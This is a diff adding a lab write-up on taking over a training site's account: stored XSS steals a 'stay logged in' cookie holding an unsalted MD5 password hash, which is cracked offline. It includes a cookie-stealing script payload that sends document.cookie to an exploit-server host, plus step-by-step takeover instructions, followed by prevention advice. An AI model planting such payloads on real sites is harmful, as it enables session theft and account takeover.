@@ -1,0 +1,107 @@
+==================================================
+Authentication Lab 10: Offline Password Cracking via Cookie and XSS
+==================================================
+
+=======================
+WHAT THIS LAB IS ABOUT
+=======================
+
+The site has a "Stay logged in" option that stores a cookie containing a hash of the user's password. The comment section also has a stored XSS vulnerability.
+We use the XSS to make the victim's browser send its stay-logged-in cookie to our exploit server. We then crack the hash offline, log in as Carlos, and delete his account.
+
+Goal: steal Carlos's stay-logged-in cookie, recover his password, log in as him, and delete his account.
+
+==============================
+HOW THE WEBSITE NORMALLY WORKS
+==============================
+
+When you log in with "Stay logged in" selected, the server sets a stay-logged-in cookie.
+The cookie has the form base64(username:md5(password)), so the browser can prove who you are on later visits without asking for your password again.
+
+=======================
+ WHAT IS THE PROBLEM
+=======================
+
+Two weaknesses combine into a full account takeover.
+First, the cookie contains an unsalted MD5 hash of the password, which is as useful to an attacker as the password itself. Anyone who can read the cookie can test common passwords against the hash.
+Second, the comment field stores HTML without encoding it. A script placed in a comment runs in the browser of every visitor who views that post, including Carlos.
+
+===========================
+THREE THINGS TO UNDERSTAND
+===========================
+
+Stored XSS: Script saved on the server that runs in other users' browsers when they view the page.
+Unsalted MD5: A fast hash with no secret mixed in. A list of common passwords can be hashed and compared against the stolen value.
+Exfiltration: The payload sends document.cookie to a server we control. The cookie then appears in our exploit server's access log.
+
+======================================
+THE ATTACK
+======================================
+
+Our comment contains this payload:
+
+<script>document.location='//YOUR-EXPLOIT-SERVER-ID.exploit-server.net/'+document.cookie</script>
+
+When Carlos views the post, his browser runs the script. It requests the exploit server with his cookies in the URL path, so the stay-logged-in value appears in our access log.
+We Base64-decode that value to get carlos:<md5 hash>, look the hash up against common passwords, and find onceuponatime.
+We then log in as Carlos and delete his account.
+
+============================
+HOW TO SOLVE IT MANUALLY
+============================
+
+Step 1: Log in as wiener:peter with "Stay logged in" ticked. Decode the stay-logged-in cookie in Burp Decoder to confirm the format is username:md5(password).
+
+Step 2: Click "Go to exploit server" and note its URL. The part before .exploit-server.net is your exploit server ID.
+
+Step 3: Open any blog post while logged in as wiener and post a comment containing the XSS payload, using your own exploit server ID. Submit it.
+
+Step 4: Wait for Carlos to view the post. This happens automatically in the lab, and can take a minute or two.
+
+Step 5: On the exploit server, open the Access log. Find the line from the victim, which has the user agent "Mozilla/5.0 (Victim)". It contains a GET request with the stay-logged-in value after the path. Copy that value, which ends before " HTTP/1.1".
+
+Step 6: Decode the value in Burp Decoder (Base64). The result is carlos:26323c16d5f4dabff3bb136f2460a943.
+
+Step 7: Search the MD5 hash in a search engine, or test common passwords against it. The hash belongs to the password onceuponatime.
+
+Step 8: Log in to the lab as carlos with onceuponatime. Open My account, click Delete account, and confirm. The banner changes to Solved.
+
+=========================
+WHAT THIS SCRIPT DOES
+=========================
+
+The script automates the offline part only. The XSS and the access log happen in the browser, because the cookie must come from Carlos's browser.
+
+* It asks for the lab URL and the stay-logged-in value copied from the access log.
+* It removes any prefix or extra text from the pasted value, then Base64-decodes it into the username and hash.
+* It hashes each candidate password from passwords.txt and compares the result with the stolen hash.
+* It logs in as the recovered user.
+* It sends a delete request for the account.
+
+The delete endpoint in the script was a guess, and it returned 200 without confirming the account was removed. The solve was completed in the browser, so the banner is the real check.
+
+=============================
+WHY THIS HAPPENS
+=============================
+
+The stay-logged-in cookie stores a value that is effectively the password for anyone who can read it.
+The comment field lets an attacker run a script in another user's browser, so the attacker can read that cookie.
+Unsalted MD5 is fast to compute, so a common-password list can recover many hashes in seconds.
+
+=============================
+HOW TO PREVENT THIS
+=============================
+
+Never store password hashes in cookies. Use a random token stored on the server and linked to the account, and revoke it when the password changes.
+Set cookies as HttpOnly and Secure, so scripts cannot read them.
+Encode output in comments, so user input is displayed as text, not run as script.
+Add a Content Security Policy to limit where scripts can load from and send data to.
+Hash passwords with a slow, salted algorithm such as bcrypt, scrypt, or Argon2.
+
+=============================
+ KEY POINTS TO REMEMBER
+=============================
+A password hash in a cookie is as dangerous as the password once it is stolen.
+XSS plus a weak cookie design gives an attacker full account takeover.
+Each weakness is serious alone, but together they make the attack easy.
+Use HttpOnly cookies, output encoding, server-side session tokens, and slow salted hashing together.
